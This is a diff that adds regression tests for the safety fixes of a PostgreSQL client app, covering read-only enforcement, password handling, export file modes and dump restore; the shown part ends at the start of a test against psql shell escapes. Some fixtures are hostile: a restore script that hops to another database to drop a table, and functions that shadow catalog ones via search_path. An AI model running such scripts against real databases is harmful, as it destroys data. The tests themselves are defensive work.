@@ -1,0 +1,746 @@
+/// Regressions for the independent safety passes in docs/REVIEW-2026-12-29.md (R55..R75).
+namespace testkit
+
+/// Permission bits of a file.
+priv fn r5_mode(path: str) -> u16 needs { std.sys.Fs } {
+    let found: Option<std.sys.Stat> = try std.sys.Fs.stat(path)
+    match found { .Some(st) => st.mode & 511u16, .None => 0u16 }
+}
+
+priv fn r5_table(t: testkit.Harness) -> view app.TableTab from { t } { t.s.app.windows[0].tabs[0].table }
+
+/// Opens a query tab holding `text` with `anchor..caret` selected.
+priv fn r5_query(mut t: testkit.Harness, text: str, anchor: u64, caret: u64) {
+    r4_act(mut t, .NewQueryTab)
+    let tab = t.s.app.windows[0].tabs[t.s.app.windows[0].active].id
+    r4_act(mut t, .Editor { tab, msg: editor.Msg { act: .Insert { text: text.clone() } } })
+    r4_act(mut t, .Editor { tab, msg: editor.Msg { act: .Select { anchor, caret } } })
+}
+
+priv fn r5_text(t: testkit.Harness) -> str {
+    let w = t.s.app.windows[0]
+    w.tabs[w.active].query.editor.text()
+}
+
+/// Exports the table to a CSV file, replacing one that is there.
+priv fn r5_export(mut t: testkit.Harness, path: str) needs { pq.Libpq, std.sys.Fs, std.sys.Clock, std.sys.Env, std.sys.Process } {
+    t.click(testkit.action("export"))
+    t.fill(testkit.in_body("dialog").child("path"), path)
+    let csv = testkit.in_body("dialog").child("actions").child("csv")
+    t.click(csv)
+    if t.s.app.windows[0].dialog is .Export { .. } { t.click(csv) }
+}
+
+test "[EDIT-08] R55 an apply asks the session itself which server it writes to" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_server")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_server")
+        t.edit_cell(0, 1, "for another server")
+        // Everything the app remembers says the session reaches where the rows were
+        // read; behind a pooler only the transaction itself can tell.
+        t.s.app.windows[0].tabs[0].table.staged_on = "another/1"
+        t.s.app.windows[0].server = "another/1"
+        r4_apply(mut t)
+        assert r4_value("dbx_r5_server", "select name from shop.item where id = 1") == "item-1"
+        assert r4_staged(t) == 1 && t.shows("another server")
+        assert t.s.app.windows[0].tx is .Idle
+
+        // Inside the user's own transaction, which stays usable.
+        r4_sql(mut t, "begin; insert into shop.item(name) values ('mine')")
+        r4_apply(mut t)
+        assert t.s.app.windows[0].tx is .InTransaction && r4_staged(t) == 1
+        r4_sql(mut t, "commit")
+        assert r4_value("dbx_r5_server", "select string_agg(name, ',' order by id) from shop.item where id in (1, 6)") == "item-1,mine"
+        r4_drop("dbx_r5_server")
+    }
+}
+
+test "[EDIT-08] R55 the session, not the catalog connection, is asked which server it is" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_ask")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_ask")
+        let on_session: u64 = 0
+        let on_meta: u64 = 0
+        r4_act(mut t, .Db { event: .Connected { key: t.s.app.windows[0].meta_key(), server_version: 170000 } })
+        for e in t.s.app.take_effects() {
+            if e is .Db { command } { if command is .Run { statement, .. } && statement.sql.contains("system_identifier") { on_meta += 1 } }
+        }
+        r4_act(mut t, .Db { event: .Connected { key: t.s.app.windows[0].session_key(), server_version: 170000 } })
+        for e in t.s.app.take_effects() {
+            if e is .Db { command } { if command is .Run { statement, .. } && statement.sql.contains("system_identifier") { on_session += 1 } }
+        }
+        assert on_meta == 0 && on_session == 1
+        r4_drop("dbx_r5_ask")
+    }
+}
+
+test "[EDIT-08] R55 rows read from an unknown server are not taken for the next one's" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_unknown")
+        testkit.exec("postgres", "drop role if exists dbx_r5_user")
+        testkit.exec("postgres", "create role dbx_r5_user login password 'testpw'")
+        testkit.exec("dbx_r5_unknown", "revoke execute on function pg_catalog.pg_control_system() from public; grant usage on schema shop to dbx_r5_user; grant all on all tables in schema shop to dbx_r5_user; grant all on all sequences in schema shop to dbx_r5_user")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.fill(testkit.form("user"), "dbx_r5_user")
+        r4_open(mut t, "dbx_r5_unknown")
+        // Within one session an answer is not needed.
+        t.edit_cell(0, 1, "same session")
+        r4_apply(mut t)
+        assert r4_value("dbx_r5_unknown", "select name from shop.item where id = 1") == "same session"
+        t.edit_cell(0, 1, "after a reconnect")
+        t.run_command("disconnect")
+        t.click(testkit.status("reconnect"))
+        t.pump()
+        assert t.s.app.windows[0].conn is .Connected && r4_staged(t) == 1
+        r4_apply(mut t)
+        assert r4_value("dbx_r5_unknown", "select name from shop.item where id = 1") == "same session"
+        assert r4_staged(t) == 1 && t.shows("could not be checked")
+        r4_drop("dbx_r5_unknown")
+        testkit.exec("postgres", "drop role if exists dbx_r5_user")
+    }
+}
+
+test "[CONN-07] R56 a tab whose lookup died with the catalog connection can be refreshed" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_lookup")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_lookup")
+        for again in ["refresh", "reconnect"] {
+            // As it is when the answer to the lookup was the lost connection.
+            t.s.app.windows[0].tabs[0].table.meta = .None
+            t.s.app.windows[0].tabs[0].table.rel.oid = ""
+            t.s.app.windows[0].tabs[0].table.loading = false
+            t.s.app.windows[0].tabs[0].table.error = "server closed the connection"
+            if again == "refresh" {
+                t.run_command("refresh")
+            } else {
+                r4_act(mut t, .Db { event: .Lost { key: t.s.app.windows[0].meta_key(), message: "gone" } })
+            }
+            t.pump()
+            assert r5_table(t).meta.is_some() && r5_table(t).error.is_empty() && r4_shown(t, 0, 1) == "item-1"
+        }
+        r4_drop("dbx_r5_lookup")
+    }
+}
+
+test "[SAFE-02] R59 cancel does not interrupt the user's commit" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_commit")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_commit")
+        r4_sql(mut t, "begin; insert into shop.item(name) values ('mine')")
+        r4_act(mut t, .Commit)
+        let spared = false
+        for e in t.s.app.take_effects() {
+            if e is .Db { command } { if command is .Run { statement, .. } { spared = statement.sql == "commit" && statement.no_cancel } }
+        }
+        assert spared
+        r4_drop("dbx_r5_commit")
+    }
+}
+
+test "[CONN-07] R61 a lookup that keeps killing the catalog connection is not retried for ever" {
+    let t = app.App.new()
+    let cmds: ui.Cmds<app.Msg> = ui.Cmds.new()
+    t.windows[0].conn = .Connected
+    let id = t.ctx.new_tab_id()
+    t.windows[0].tabs.push(app.Tab { id, kind: .Table, title: "a.b", table: app.TableTab { rel: model.Relation { oid: "1", schema: "a", name: "b", kind: "r" } }, query: app.QueryTab { editor: editor.State.new("") }, grid: grid.State.new(ui.key("g")) })
+    let key = t.windows[0].meta_key()
+    t.windows[0].tabs[0].table.loading = false
+    t.windows[0].meta_down = true
+    app.update(mut t, app.Msg { win: 1, act: .Refresh }, mut cmds)
+    let connects: u64 = 0
+    for _ in 0..10 {
+        app.update(mut t, app.Msg { win: 1, act: .Db { event: .Lost { key, message: "gone" } } }, mut cmds)
+        // It comes back and answers the first thing it is asked, then dies again.
+        let first: u64 = 0
+        for e in t.take_effects() {
+            if e is .Db { command } {
+                if command is .Connect { .. } { connects += 1 }
+                if command is .Run { job, key: k, .. } && k.meta && first == 0 { first = job }
+            }
+        }
+        if first != 0 { app.update(mut t, app.Msg { win: 1, act: .Db { event: .Finished { key, job: first, results: [dbcore.ResultSet {}], tx: .Idle, notices: "", ms: 1 } } }, mut cmds) }
+    }
+    assert connects == 2
+}
+
+test "[SQL-10] R62 formatting whole lines keeps the next line out of a comment" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r5_query(mut t, "delete   from t -- all of them?\nwhere id = 5;", 0, 32)
+        t.run_command("format sql")
+        assert r5_text(t) == "delete from t -- all of them?\nwhere id = 5;"
+        // A selection that starts at the line break after a comment.
+        r5_query(mut t, "-- note\ndelete   from t where id = 5;", 7, 37)
+        t.run_command("format sql")
+        assert r5_text(t).starts_with("-- note\ndelete from t")
+        // And the words either side of a selection stay apart.
+        r5_query(mut t, "select  a  from t", 6, 11)
+        t.run_command("format sql")
+        assert r5_text(t) == "select  a  from t"
+    }
+}
+
+test "[IO-05] R63 two runs of the app do not read each other's tool results" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let base = dir.join(".")?
+        let a = host.open("$base/config", "$base/scratch")
+        let b = host.open("$base/config", "$base/scratch")
+        let msgs: Vec<app.Msg> = []
+        let platform: Vec<app.Effect> = []
+        // The first run's tool fails while the second's is still working.
+        a.perform(app.Effect.RunTool { win: 1, run: 7, program: "/bin/sh", args: ["-c", "echo OLD; exit 3"], password: "", env: [], creates: "", replace: false }, mut msgs, mut platform)
+        b.perform(app.Effect.RunTool { win: 1, run: 9, program: "/bin/sh", args: ["-c", "sleep 1; echo NEW"], password: "", env: [], creates: "", replace: false }, mut msgs, mut platform)
+        let out: Vec<app.Msg> = []
+        for _ in 0..100 {
+            if !out.is_empty() { break }
+            std.time.sleep(std.time.millis(50))
+            b.tick(mut out)
+        }
+        assert out.len() == 1
+        if out[0].act is .ToolDone { run, ok, output } { assert run == 9 && ok && output.trim() == "NEW" } else { assert false }
+        let old: Vec<app.Msg> = []
+        a.tick(mut old)
+        assert old.len() == 1
+        if old[0].act is .ToolDone { run, ok, output } { assert run == 7 && !ok && output.trim() == "OLD" } else { assert false }
+        a.shutdown()
+        b.shutdown()
+    }
+}
+
+test "[SAFE-01] R64 a read-only connection is refused writes here too, and says when the server will not" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_readonly")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.click(testkit.form("readonly"))
+        r4_open(mut t, "dbx_r5_readonly")
+        assert !t.shows("does not enforce read-only")
+        // As a pooler that drops `options` leaves the session.
+        r4_sql(mut t, "set default_transaction_read_only = off")
+        r4_sql(mut t, "update shop.item set name = 'written' where id = 1")
+        r4_sql(mut t, "begin; delete from shop.item where id = 2; commit")
+        assert r4_value("dbx_r5_readonly", "select string_agg(name, ',' order by id) from shop.item where id < 3") == "item-1,item-2"
+        // Reads still run.
+        t.cmd('t')
+        t.type_text("select count(*) as rows_there from shop.item")
+        t.key(.Enter, ui.Mods { cmd: true })
+        assert t.shows("rows_there")
+        // The session answers what it was asked on connecting.
+        r4_act(mut t, .Db { event: .Connected { key: t.s.app.windows[0].session_key(), server_version: 170000 } })
+        t.pump()
+        assert t.shows("does not enforce read-only")
+        r4_drop("dbx_r5_readonly")
+    }
+}
+
+test "[IO-04] R65 JSON columns take a JSON file's strings as JSON" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_json")
+        testkit.exec("dbx_r5_json", "create table shop.doc(id int primary key, body jsonb, plain json, note text)")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let root = dir.join(".")?
+        std.sys.write_text("$root/doc.json", r#"[{"id": 1, "body": "123", "plain": "null", "note": "null"}, {"id": 2, "body": {"a": "b"}, "plain": 5, "note": "x"}, {"id": 3, "body": null, "plain": "say \"hi\"", "note": null}]"#)?
+        let t = testkit.start(root)
+        defer t.close()
+        t.connect("dbx_r5_json")
+        t.click_schema("shop")
+        t.click_table("doc")
+        t.click(testkit.action("import"))
+        let dialog = testkit.in_body("dialog")
+        t.fill(dialog.child("path"), "$root/doc.json")
+        t.key(.Enter)
+        assert t.shows("body=\"123\"")
+        t.click(dialog.child("actions").child("import"))
+        assert r4_staged(t) == 3
+        r4_apply(mut t)
+        assert r4_value("dbx_r5_json", "select string_agg(coalesce(body::text, 'NULL') || '|' || coalesce(plain::text, 'NULL') || '|' || coalesce(note, 'NULL'), ';' order by id) from shop.doc") == "\"123\"|\"null\"|null;{\"a\": \"b\"}|5|x;NULL|\"say \\\"hi\\\"\"|NULL"
+        r4_drop("dbx_r5_json")
+    }
+}
+
+test "[EDIT-02] R67 what is typed in an open cell editor is not lost" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_draft")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_draft")
+        let typed: Vec<(u64, str)> = [(0, "by apply"), (1, "by reload"), (2, "by discard")]
+        for pair in typed {
+            let (x, y) = t.cell(pair.0, 1)
+            t.click_at(x, y)
+            t.key(.Enter)
+            t.key(.Char { ch: 'a' }, ui.Mods { cmd: true })
+            t.type_text(pair.1)
+            if pair.0 == 0 {
+                t.cmd('s')
+                assert t.shows("by apply") && t.shows("run in one transaction")
+                t.cmd('s')
+                assert r4_value("dbx_r5_draft", "select name from shop.item where id = 1") == "by apply"
+            } else if pair.0 == 1 {
+                t.cmd('r')
+                assert r4_staged(t) == 1 && r4_shown(t, 1, 1) == "by reload"
+            } else {
+                r4_act(mut t, .Discard)
+                assert r4_staged(t) == 2
+                r4_act(mut t, .CloseDialog)
+            }
+        }
+        r4_drop("dbx_r5_draft")
+    }
+}
+
+test "[SQL-03] R68 saving and exporting do not open files to others" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_modes")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let root = dir.join(".")?
+        std.sys.Fs.make_dir_all("$root/scratch")?
+        std.sys.write_text("$root/scratch/mine.sql", "select 1")?
+        r4_sh("chmod 600 '$root/scratch/mine.sql'")
+        let t = testkit.start(root)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_modes")
+        r4_act(mut t, .OpenScratch { file: "mine.sql" })
+        t.pump()
+        let tab = t.s.app.windows[0].tabs[t.s.app.windows[0].active].id
+        r4_act(mut t, .Editor { tab, msg: editor.Msg { act: .Insert { text: "-- more" } } })
+        t.pump()
+        assert r4_read("$root/scratch/mine.sql").contains("-- more") && r5_mode("$root/scratch/mine.sql") == 384u16
+        // A result written from memory, and one written as it arrives.
+        t.key(.Char { ch: 'a' }, ui.Mods { cmd: true })
+        r4_act(mut t, .RunAll)
+        t.pump()
+        r4_act(mut t, .ExportDialog)
+        t.pump()
+        t.fill(testkit.in_body("dialog").child("path"), "$root/result.csv")
+        t.click(testkit.in_body("dialog").child("actions").child("csv"))
+        assert r5_mode("$root/result.csv") == 384u16
+        r4_act(mut t, .SelectTab { index: 0 })
+        t.pump()
+        r5_export(mut t, "$root/rows.csv")
+        assert r4_read("$root/rows.csv").contains("item-1") && r5_mode("$root/rows.csv") == 384u16
+        // One the user opened to a group stays so.
+        r4_sh("chmod 640 '$root/rows.csv'")
+        r5_export(mut t, "$root/rows.csv")
+        assert r5_mode("$root/rows.csv") == 416u16
+        r4_drop("dbx_r5_modes")
+    }
+}
+
+test "[EDIT-01] R70 deleting is not undone by a mixed selection, and an erased NULL stays NULL" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_delete")
+        testkit.exec("dbx_r5_delete", "alter table shop.item add note text")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_delete")
+        let (x, y) = t.cell(1, 1)
+        t.click_at(x, y)
+        t.click(testkit.action("delete"))
+        r4_act(mut t, .Grid { tab: t.s.app.windows[0].tabs[0].id, msg: .SelectAll })
+        t.click(testkit.action("delete"))
+        assert r4_staged(t) == 5
+        // All of it marked: once more takes the marks away.
+        t.click(testkit.action("delete"))
+        assert r4_staged(t) == 0
+
+        // The record's field, and the grid's.
+        let page = r5_table(t).loaded
+        r4_act(mut t, .RecordField { row: 0, col: 3, page, text: "x" })
+        r4_act(mut t, .RecordField { row: 0, col: 3, page, text: "" })
+        assert r4_staged(t) == 0
+        let (x, y) = t.cell(0, 3)
+        t.click_at(x, y)
+        t.key(.Enter)
+        t.type_text("x")
+        t.key(.Backspace)
+        t.key(.Enter)
+        assert r4_staged(t) == 0
+
+        // What is typed in a new row's open editor is that row's, and goes with it.
+        t.click(testkit.action("insert"))
+        t.click(testkit.action("insert"))
+        let (x, y) = t.cell(5, 1)
+        t.click_at(x, y)
+        t.key(.Enter)
+        t.type_text("first new row")
+        assert r5_table(t).staged.inserts.len() == 2
+        t.click(testkit.action("delete"))
+        assert r5_table(t).staged.inserts.len() == 2 && t.shows("Select whole rows to delete them")
+        t.click_at(t.cell(5, 2).0, t.cell(5, 2).1)
+        t.click(testkit.action("delete"))
+        assert r5_table(t).staged.inserts.len() == 1
+        r4_act(mut t, .Grid { tab: t.s.app.windows[0].tabs[0].id, msg: .CommitEdit { advance: false } })
+        assert r4_staged(t) == 1 && r5_table(t).staged.inserts[0].is_empty()
+        r4_drop("dbx_r5_delete")
+    }
+}
+
+test "[EDIT-08] R74 discarding staged changes is asked about first" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_discard")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_discard")
+        t.edit_cell(0, 1, "work")
+        t.click(testkit.action("discard"))
+        assert r4_staged(t) == 1 && t.shows("have not been applied")
+        t.click(testkit.in_body("dialog").child("actions").child("close"))
+        assert r4_staged(t) == 1 && r4_shown(t, 0, 1) == "work"
+        t.click(testkit.action("discard"))
+        t.click(testkit.in_body("dialog").child("actions").child("discard"))
+        // The tab stays.
+        assert r4_staged(t) == 0 && r4_shown(t, 0, 1) == "item-1"
+        r4_drop("dbx_r5_discard")
+    }
+}
+
+test "[IO-05] R61 the shown pg_dump command carries everything the run is given" {
+    let p = model.Profile { name: "x", sslmode: "verify-full", sslrootcert: "/tmp/my ca.pem" }
+    for k in [("options", "-c search_path=shop"), ("sslsni", "0"), ("sslcrldir", "/crl"), ("gsslib", "gssapi"), ("application_name", "vein")] {
+        p.extra.push(model.ProfileParam { key: k.0.clone(), value: k.1.clone() })
+    }
+    let shown = app.dump_command(app.Dump { path: "/tmp/x.sql" }, p)
+    for want in ["PGSSLMODE=verify-full", "PGSSLROOTCERT='/tmp/my ca.pem'", "PGOPTIONS='-c search_path=shop'", "PGSSLSNI=0", "PGSSLCRLDIR=/crl", "PGGSSLIB=gssapi"] {
+        assert shown.contains(want)
+    }
+}
+
+test "[IO-02] R75 Copy as UPDATE names the row as the server has it, in the table that holds it" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_copy")
+        testkit.exec("dbx_r5_copy", "create table shop.part() inherits (shop.item); insert into shop.part values (1, 'child', 7)")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_copy")
+        t.edit_cell(0, 0, "100")
+        let tab = t.s.app.windows[0].tabs[0].id
+        r4_act(mut t, .Grid { tab, msg: .SelectAll })
+        r4_act(mut t, .CopySpecial)
+        t.pump()
+        t.key(.Char { ch: '5' })
+        t.pump()
+        let sql = t.clipboard.clone()
+        assert sql.contains("UPDATE")
+        testkit.exec("dbx_r5_copy", sql)
+        assert r4_value("dbx_r5_copy", "select string_agg(id || ':' || name, ',' order by id, name) from only shop.item where id in (1, 100)") == "100:item-1"
+        assert r4_value("dbx_r5_copy", "select id || ':' || name from shop.part") == "1:child"
+        r4_drop("dbx_r5_copy")
+    }
+}
+
+test "[CAT-01] R75 a function of the user's cannot stand in for a catalog one" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_shadow")
+        testkit.exec("dbx_r5_shadow", """
+            create function public.unnest(int2[]) returns setof int2 language sql as 'select 99::int2';
+            create function public.length(name) returns int language sql as 'select 1/0';
+            alter database dbx_r5_shadow set search_path = public, pg_catalog;
+            """)
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_open(mut t, "dbx_r5_shadow")
+        let keyed = match r5_table(t).meta { .Some(m) => m.key.len(), .None => 0 }
+        assert keyed == 1
+        assert testkit.query("dbx_r5_shadow", model.SEARCH_SQL.replace("$$1", "'%item%'").replace("$$2", "'%'")).error.is_none()
+        r4_drop("dbx_r5_shadow")
+    }
+}
+
+test "[IO-05] R75 a script that changes database is not restored" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_here")
+        r4_seed("dbx_r5_there")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let root = dir.join(".")?
+        std.sys.write_text("$root/all.sql", "create table one(n int);\n\\connect dbx_r5_there\ndrop table shop.item;\n")?
+        let t = testkit.start(root)
+        defer t.close()
+        t.connect("dbx_r5_here")
+        t.run_command("restore a dump")
+        t.fill(testkit.in_body("dialog").child("path"), "$root/all.sql")
+        t.click(testkit.in_body("dialog").child("actions").child("run"))
+        assert r4_value("dbx_r5_there", "select to_regclass('shop.item')::text") == "shop.item"
+        assert r4_value("dbx_r5_here", "select to_regclass('one')::text") == "NULL"
+        assert t.shows("Failed") && t.shows("another database")
+        r4_drop("dbx_r5_here")
+        r4_drop("dbx_r5_there")
+    }
+}
+
+test "[SQL-05] R75 an error does not move the caret of someone who typed on" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_caret")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.connect("dbx_r5_caret")
+        r5_query(mut t, "select nope", 0, 0)
+        let i = t.s.app.windows[0].active
+        let tab = t.s.app.windows[0].tabs[i].id
+        // Sent, and typed on before the answer is taken.
+        r4_act(mut t, .RunAll)
+        r4_act(mut t, .Editor { tab, msg: editor.Msg { act: .Move { to: .DocEnd, extend: false } } })
+        r4_act(mut t, .Editor { tab, msg: editor.Msg { act: .Insert { text: ", 2" } } })
+        t.pump()
+        assert t.shows("nope") && t.s.app.windows[0].tabs[i].query.editor.caret() == 14
+        r4_drop("dbx_r5_caret")
+    }
+}
+
+test "[CONN-03] R73 a bullet deleted from the masked password clears it rather than guess which" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.fill(testkit.form("password"), "abc")
+        assert t.s.app.windows[0].form.password == "abc"
+        // Deletes the "b"; from the bullets alone it could be any of the three.
+        t.key(.Left)
+        t.key(.Backspace)
+        assert t.s.app.windows[0].form.password == ""
+        t.type_text("xyz")
+        assert t.s.app.windows[0].form.password == "xyz"
+    }
+}
+
+test "[SQL-01] C1 pasting when the clipboard holds no text keeps the selection" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r4_act(mut t, .NewQueryTab)
+        t.pump()
+        t.click(app.editor_focus_id(t.active_tab()))
+        t.type_text("select precious")
+        t.cmd('a')
+        // An image reads as no text at all.
+        t.clipboard = ""
+        t.cmd('v')
+        assert r5_text(t) == "select precious"
+        t.clipboard = "select 2"
+        t.cmd('v')
+        assert r5_text(t) == "select 2"
+    }
+}
+
+/// A tab over a file that can no longer be written, with text typed and its save
+/// still on its way.
+priv fn r5_doomed(mut t: testkit.Harness, root: str) needs { pq.Libpq, std.sys.Fs, std.sys.Clock, std.sys.Env, std.sys.Process } fails { std.sys.IoError } {
+    std.sys.Fs.make_dir_all("$root/away")?
+    std.sys.write_text("$root/away/q.sql", "")?
+    r4_act(mut t, .OpenScratch { file: "$root/away/q.sql" })
+    t.pump()
+    std.sys.Fs.remove("$root/away/q.sql")?
+    std.sys.Fs.remove("$root/away")?
+    r4_act(mut t, .Editor { tab: t.active_tab(), msg: editor.Msg { act: .Insert { text: "precious" } } })
+}
+
+test "[EDIT-08] C4 closing right after typing waits to hear that the text was saved" {
+    provide { pq.Libpq, std.sys.Host } {
+        for how in ["tab", "window", "quit"] {
+            let dir = std.r#test.TempDir.with_prefix("dbx")?
+            defer std.r#test.TempDir.close_quiet(move dir)
+            let root = dir.join(".")?
+            let t = testkit.start(root)
+            defer t.close()
+            r5_doomed(mut t, root)?
+            // In the same turn, before anything was written.
+            if how == "tab" { r4_act(mut t, .CloseActiveTab) } else if how == "window" { r4_act(mut t, .CloseWindow) } else { r4_act(mut t, .Quit) }
+            t.pump()
+            assert t.s.app.windows.len() == 1 && !t.s.app.ctx.quitting
+            assert t.s.app.windows[0].tabs.len() == 1 && r5_text(t) == "precious"
+            assert !(t.s.app.windows[0].dialog is .Closed)
+        }
+        // Text that is saved holds nothing up.
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        r5_query(mut t, "select 1", 0, 0)
+        r4_act(mut t, .CloseActiveTab)
+        t.pump()
+        assert t.s.app.windows[0].tabs.is_empty() && t.s.app.windows[0].dialog is .Closed
+    }
+}
+
+test "[CONN-03] C5 a password that arrives late does not go to another server's form" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.s.app.profiles = [model.Profile { name: "prod", host: "prod.example" }, model.Profile { name: "dev", host: "dev.example" }]
+        let _ = t.keychain.insert(t.s.app.profiles[0].account(), "prod secret")
+        r4_act(mut t, .UseProfile { index: 0 })
+        r4_act(mut t, .UseProfile { index: 1 })
+        t.pump()
+        assert t.s.app.windows[0].form.host == "dev.example" && t.s.app.windows[0].form.password == ""
+        // Nor to a server typed over the saved one meanwhile.
+        r4_act(mut t, .UseProfile { index: 0 })
+        r4_act(mut t, .FormHost { text: "other.example" })
+        t.pump()
+        assert t.s.app.windows[0].form.password == ""
+        r4_act(mut t, .UseProfile { index: 0 })
+        t.pump()
+        assert t.s.app.windows[0].form.password == "prod secret"
+    }
+}
+
+test "[CONN-03] C5 the old password goes only once its replacement is stored" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let t = testkit.start(dir.join(".")?)
+        defer t.close()
+        t.fill(testkit.form("name"), "work")
+        t.fill(testkit.form("host"), "old.example")
+        t.fill(testkit.form("password"), "secret")
+        t.click(testkit.form("actions").child("save"))
+        let old = t.s.app.profiles[0].account()
+        assert t.keychain.get_cloned(old) == .Some("secret")
+        t.keychain_denied = true
+        t.fill(testkit.form("host"), "new.example")
+        t.click(testkit.form("actions").child("save"))
+        assert t.keychain.get_cloned(old) == .Some("secret") && t.shows("keychain refused")
+        t.keychain_denied = false
+        t.fill(testkit.form("host"), "newer.example")
+        t.click(testkit.form("actions").child("save"))
+        assert t.keychain.get_cloned(t.s.app.profiles[0].account()) == .Some("secret")
+
+        // A restored window whose password is withheld does not connect without it.
+        t.s.app.windows[0].conn = .Disconnected
+        let account = app.form_account(t.s.app.windows[0].form)
+        r4_act(mut t, .PasswordRestored { account, password: "", connect: true, denied: true })
+        assert t.s.app.windows[0].conn is .Disconnected && t.s.app.windows[0].status.contains("keychain")
+    }
+}
+
+test "[EDIT-08] C17 the question about quitting is asked in the window in use" {
+    provide { pq.Libpq, std.sys.Host } {
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let root = dir.join(".")?
+        let t = testkit.start(root)
+        defer t.close()
+        r5_doomed(mut t, root)?
+        t.pump()
+        t.cmd('n')
+        t.s.win = 2
+        t.paint()
+        r4_act(mut t, .Quit)
+        t.pump()
+        assert t.shows("Quit and lose this work?") && t.shows("Window 1: ")
+        assert t.s.app.windows[0].dialog is .Closed && !t.s.app.ctx.quitting
+        t.click(testkit.root().child("body").child("dialog").child("actions").child("discard"))
+        assert t.s.app.ctx.quitting
+    }
+}
+
+test "[IO-05] A1 a restored script cannot run programs through psql" {
+    provide { pq.Libpq, std.sys.Host } {
+        r4_seed("dbx_r5_meta")
+        let dir = std.r#test.TempDir.with_prefix("dbx")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let root = dir.join(".")?
+        let t = testkit.start(root)
+        defer t.close()
